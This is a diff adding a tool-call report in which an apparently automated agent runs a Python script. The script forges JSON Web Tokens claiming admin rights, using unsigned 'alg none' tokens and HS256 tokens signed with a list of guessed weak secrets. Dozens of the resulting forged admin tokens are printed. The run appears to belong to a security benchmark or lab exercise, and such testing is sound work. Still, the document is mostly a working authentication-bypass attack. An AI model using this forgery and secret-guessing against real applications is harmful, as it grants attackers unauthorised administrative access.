@@ -1,0 +1,158 @@
+# Tool Call Report: bash
+
+## Basic Info
+
+- **Tool**: bash
+- **Call ID**: tool-call-27582f08421e41996784d271
+- **Identifier**: gen_jwt_tokens
+
+## Parameters
+
+### Parsed Parameters (YAML)
+
+``````````yaml
+accepted-exit-codes: "0"
+accepted_exit_codes: ""
+command: |-
+    python3 - <<'EOF'
+    import base64,hmac,hashlib,json
+
+    def b64(d): return base64.urlsafe_b64encode(d).rstrip(b'=').decode()
+
+    payloads={
+     'admin1':{'username':'admin','user_id':1,'user_type':'admin'},
+     'admin0':{'username':'admin','user_id':0,'user_type':'admin'},
+     'adminA':{'username':'administrator','user_id':10000,'user_type':'admin'},
+     'test_esc':{'username':'test','user_id':10032,'user_type':'admin'},
+    }
+    print('--- alg none ---')
+    h=b64(json.dumps({'alg':'none','typ':'JWT'},separators=(',',':')).encode())
+    for k,p in payloads.items():
+        print(k, h+'.'+b64(json.dumps(p,separators=(',',':')).encode())+'.')
+    print('--- hs256 weak secrets ---')
+    secrets=['secret','your-secret-key','dev','changeme','super-secret','flask-secret-key','trading','jwt-secret','password','test','admin','key','s3cr3t','supersecret','trading-platform','my-secret-key','SECRET_KEY']
+    for s in secrets:
+        hs=b64(json.dumps({'alg':'HS256','typ':'JWT'},separators=(',',':')).encode())
+        for k,p in payloads.items():
+            body=hs+'.'+b64(json.dumps(p,separators=(',',':')).encode())
+            sig=b64(hmac.new(s.encode(),body.encode(),hashlib.sha256).digest())
+            print(s,k,body+'.'+sig)
+    EOF
+runtime_id: 74bed762-64a1-43a1-98d6-3d8e63272fa3
+shell: ""
+timeout: 30
+``````````
+
+## Execution Result Preview
+
+``````````
+RESULT:
+{
+  "accepted_exit_codes": [
+    0
+  ],
+  "duration_ms": 66,
+  "exit_code": 0,
+  "exit_code_accepted": true,
+  "exit_code_available": true,
+  "process_completed": true,
+  "process_started": true,
+  "shell": "bash",
+  "termination_reason": "exit",
+  "timed_out": false
+}
+
+OBSERVATIONS:
+[info] Auto-detected linux, using bash shell
+[info] Executing bash login shell with 30 seconds timeout
+[info] Stdout(stream):
+--- alg none ---
+admin1 eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.
+admin0 eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.
+adminA eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.
+test_esc eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.
+--- hs256 weak secrets ---
+secret admin1 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.Xycqc2okqOqfC8xUBRvsUdV_UsS6rBJ8JUN7ZIkWv3g
+secret admin0 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.Y2OO0EfxOy2_DGZBAz0hAwEIuzJMu4EyyoUV67-Py_c
+secret adminA eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.7GKZkIxhu47-FXXIgEEawKgzibUi_MY2UM1QFrF_tow
+secret test_esc eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.pPDCPEDsD4DdLVj3yzNU-Sb1XTH6WDiD1lT46gacgO0
+your-secret-key admin1 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.RAdcUYXRwq-3-2gnh_tfFbVX1_zqITv2-qu1DZSTo2g
+your-secret-key admin0 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.1OEa8r857p1z9qK7_YGQd_FZ6Ie0QYTtn1ytXePCxTg
+your-secret-key adminA eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.HKfEfPBzn5_MG-olOQ7d5JWnkdQAOma15kV_vTLKk5w
+your-secret-key test_esc eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.rQFsHbBP8VEUdHl5pcfdahUxE5SE5tyG6pFcs92_3Ps
+dev admin1 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.AAvp2Pdc-It6c2uY2xxq3F4TecILwS9_r58fmxGKD60
+dev admin0 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.Rjvz21b0CpvBW3TdRwl7B-MhZ8uuzN9ntKqB6Xr3FO0
+dev adminA eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.pN7uMYfYAOhrkWACScnsC4G0MI54gbYd12ZWe9DOeA4
+dev test_esc eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.rqCLmC5TcTu21JQu2WkhPqQrz61MbqSKMBU-F_ZEtR0
+changeme admin1 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.0lQA-XFjFpHg2iKuFx8H3m6Z-HLrVgBneHXsvG8fz2c
+changeme admin0 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.VocWbUws7XOGrLsv3wZ3CfRhfH4LzAmRPEI02_YEDA8
+changeme adminA eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.FW6sNpizqxR9GK-SGDyShhNhNE270Pe71jfMClyZuyk
+changeme test_esc eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.TnZdVxglOoS2tFnvZEztS4exzuRLjctQFCpPS-HLKSA
+super-secret admin1 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.WzUeuC7j8SOL3Y-DuFxl-sXBIQjLXnhGgvf1S_DCXOw
+super-secret admin0 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.7lVk2L8PFeMHMC9v171C3RyuqmLaNLswtSOepXVFVeU
+super-secret adminA eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.ep_vE8xpxIZnmgytDhcmup7nJwyRpxw7E4-QS3Z1dX4
+super-secret test_esc eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.LzUQrR1ycDExqBevqNVct7Ad4G_X_2K8wRqIBLFlFWc
+flask-secret-key admin1 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.6BFb_xwI6Fo1DCpIx_1mh4tfzxT3bmJk9k7doSKQWwY
+flask-secret-key admin0 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.xdVDLUU8UbgTQTaOpjpuU5Ac3xSsInQTWPzhmOByuNA
+flask-secret-key adminA eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.-A6ftZy_Pa0CZFPilk5slK4kpjjZw_Ita2PE83jtUuI
+flask-secret-key test_esc eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.LvOSRxzKpqR2I1jVUiVjDpuzzMPEiCjiFotgI3pc9F8
+trading admin1 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.D7a1uixNh7Cr3zoHRw8SOWF9kqjg_SczJMyjsZPp0Q8
+trading admin0 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.xv7De2gF8RflKHFCh4q2rPrPyF3tuFK_IP5QuzIcjfw
+trading adminA eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.usN0AkWpyNrLeS8H_vf_oCHjP2lIt38iyhuQJAmYjG8
+trading test_esc eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.fdMmhs1wIg-28x3NO19dHdI3wGkk31Bu7N1oO040xmg
+jwt-secret admin1 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.b_NGR11jAefJJZtahZHVjypP-RWDMaCOQMrdpAaAu1g
+jwt-secret admin0 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.ACXUhNzsFpUWvxZ2pXPoIUCBHHun0PW829ZWbZjGUQw
+jwt-secret adminA eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.jHt0rVnDavbuoPPi6-N1XhIPTFGfv9JchG3-jqsFqro
+jwt-secret test_esc eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.-vhN830HgFlCJkbNkEvS2WSwdwc_p3jq_5U0B4SbYuU
+password admin1 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.Z8DdBEPBZtusww6LxhqUYxbp3AGFVc-fPN4DJ8tHQEg
+password admin0 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.bEIKbvJPPyAtBaEJw4M1ygV5dLQzWw29D1NChhIy4PM
+password adminA eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.JjXKgF7lpTS8v7TUrv85vE6DtADr7QDoA6r5eSmTdTQ
+password test_esc eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.xGfE2w0CA6Pj6hLrY2d4KWpzHq4eEofae1eKLkb3oT8
+test admin1 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.h4sGbKT-2YfRHXwWAlp6ct84jkNGKxgzmrswp2iwBPg
+test admin0 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.NtDDctkBvOwATezVjerKKWPPOueLW7FhCT8Q1HO5TR8
+test adminA eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.TOJbC_XYLx1KZygkoDjVnB5BJVTB3L0n8tVGH-yZ4YM
+test test_esc eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.j3_-3ONMufBwd14421wDi4SEZidVMKaDgDqdqYIUyNA
+admin admin1 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.AOhJ6tMw7ftj6KNaSvhaKcKe80KYii2JWlp_c9hOOOo
+admin admin0 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.QRhPKmK6mp1xNcz1QcDOsQ-oCK12EEYCe9ZlRShsXUg
+admin adminA eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.oQIV30v5YLg_CFGEHFBdlANFuhphf7CF63JQ90GvpH8
+admin test_esc eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.Mxo_-skg-93JkFh-T_h-QSCkqLGoCcO89EwTw-4-r2E
+key admin1 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.AI4GQc1LGG8UgZQIUvLim4LiJJL6xNWxqL217mVUS9c
+key admin0 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.RUGbPhYJizfmQQdieRoJW7_45_oysbq4gzbiaac82Bo
+key adminA eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.4YrC9O3UPZXWxfXYsV5k9W6cRoeMNyQNXczy_nc8mfs
+key test_esc eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.fQ6_A06VDBCYignwmfhgf9sIZpFIlhYGzrbTWjofYKU
+s3cr3t admin1 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.iXDOFq75be6keR2XtLeVq6iraiEu11BfyYganPBrUQ0
+s3cr3t admin0 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.GmU-QTJTbH0t9wFJ34mjn5M-9A0PUJG9oY8eVeiiz70
+s3cr3t adminA eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.y7v8T-EPcshA1v_bI8UGUWpU1E-9PtfGLlSFSuyg__A
+s3cr3t test_esc eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.kqfBH0d6e3TIR3_tdFbDnHmYyksenWW_pmVPLNYR-Hk
+supersecret admin1 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.MA-XUKpez2-PbtdKXbixFFMTbB6_iaOoJbUdIV6huKQ
+supersecret admin0 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.nqQaqdJxp9QQ1gyvsepjmfajPjflKLMH5uiXhMqz3Xw
+supersecret adminA eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.TqzEcG4zBLNT9t3NakPvsQiyu_2rCaENBl6kIdW9uOM
+supersecret test_esc eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.3gOTLzcOPYdMo5xCxdn_kpNw1M5-oryuq455MNl8CXk
+trading-platform admin1 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.v4B00AnxoX6aR2dduPFGONE5kiK_NtEAPBBdD0_HorM
+trading-platform admin0 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.eY62OzlO8AU5SO50HK_IIfXa4BiyMhOn4s4qM8FbwRw
+trading-platform adminA eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.PfBX-ft0Aa5tIUH-HUuj8k7zNGh0DW9KP0exZnZw3qs
+trading-platform test_esc eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.R-bSIwrplLg-ALVMWDMpWePkxMxro3spIPbNQPFQ9as
+my-secret-key admin1 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.mHYPtQObIRX4BjbJAthoYknL_BZffqw2RQmMNpbYymE
+my-secret-key admin0 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.iXQodDTOP0rZQv8zjoExylq_GWTrcYqAshlGFveDh1I
+my-secret-key adminA eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.ya_7l3kaaz7XD5nTB6hZ8oMSBrxBIAKE2ju4jbqoppA
+my-secret-key test_esc eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.lDX_p4WjZcN68YNcuA0beOH6E32Gh49Ip-kPEXqHZbE
+SECRET_KEY admin1 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MSwidXNlcl90eXBlIjoiYWRtaW4ifQ.WHEuB8ZvipZuzdj6phyVheKJQ7OErNMPqAj1JPM9Zy4
+SECRET_KEY admin0 eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwidXNlcl9pZCI6MCwidXNlcl90eXBlIjoiYWRtaW4ifQ.c97tgdoeo4gZ3GXKLS0u5Al4mZEkoFrlUmWDqGe3Dj4
+SECRET_KEY adminA eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluaXN0cmF0b3IiLCJ1c2VyX2lkIjoxMDAwMCwidXNlcl90eXBlIjoiYWRtaW4ifQ.4SFAW1e5Oml7nrVqxGZ9vih6iYx3COcsXQcaKrfYldI
+SECRET_KEY test_esc eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6InRlc3QiLCJ1c2VyX2lkIjoxMDAzMiwidXNlcl90eXBlIjoiYWRtaW4ifQ.DmR71_Ta0Klq9PV276pqPOVklclRRhDKw6pi72otKwE
+
+[info] Process observation complete in 66ms: exit_code=0, exit_code_available=true, accepted=true, timed_out=false
+
+
+ARTIFACT:
+- combined: /home/djx/Agent/graduation project/result/yakit-home/xbow104/run_20261201-105757_pid508295/aispace/7_session_20261201_74bed/task_react-http12700132936every_time_you_-3Mr6DhyC/tool_calls/14_bash_gen_jwt_tokens/combined_output.txt
+- result: /home/djx/Agent/graduation project/result/yakit-home/xbow104/run_20261201-105757_pid508295/aispace/7_session_20261201_74bed/task_react-http12700132936every_time_you_-3Mr6DhyC/tool_calls/14_bash_gen_jwt_tokens/result.json
+``````````
+
+## Artifact Files
+
+- [Combined output](/home/djx/Agent/graduation project/result/yakit-home/xbow104/run_20261201-105757_pid508295/aispace/7_session_20261201_74bed/task_react-http12700132936every_time_you_-3Mr6DhyC/tool_calls/14_bash_gen_jwt_tokens/combined_output.txt)
+- [Stdout](/home/djx/Agent/graduation project/result/yakit-home/xbow104/run_20261201-105757_pid508295/aispace/7_session_20261201_74bed/task_react-http12700132936every_time_you_-3Mr6DhyC/tool_calls/14_bash_gen_jwt_tokens/stdout.txt)
+- [Stderr](/home/djx/Agent/graduation project/result/yakit-home/xbow104/run_20261201-105757_pid508295/aispace/7_session_20261201_74bed/task_react-http12700132936every_time_you_-3Mr6DhyC/tool_calls/14_bash_gen_jwt_tokens/stderr.txt)
+- [Result](/home/djx/Agent/graduation project/result/yakit-home/xbow104/run_20261201-105757_pid508295/aispace/7_session_20261201_74bed/task_react-http12700132936every_time_you_-3Mr6DhyC/tool_calls/14_bash_gen_jwt_tokens/result.json)
+- [Manifest](/home/djx/Agent/graduation project/result/yakit-home/xbow104/run_20261201-105757_pid508295/aispace/7_session_20261201_74bed/task_react-http12700132936every_time_you_-3Mr6DhyC/tool_calls/14_bash_gen_jwt_tokens/manifest.json)
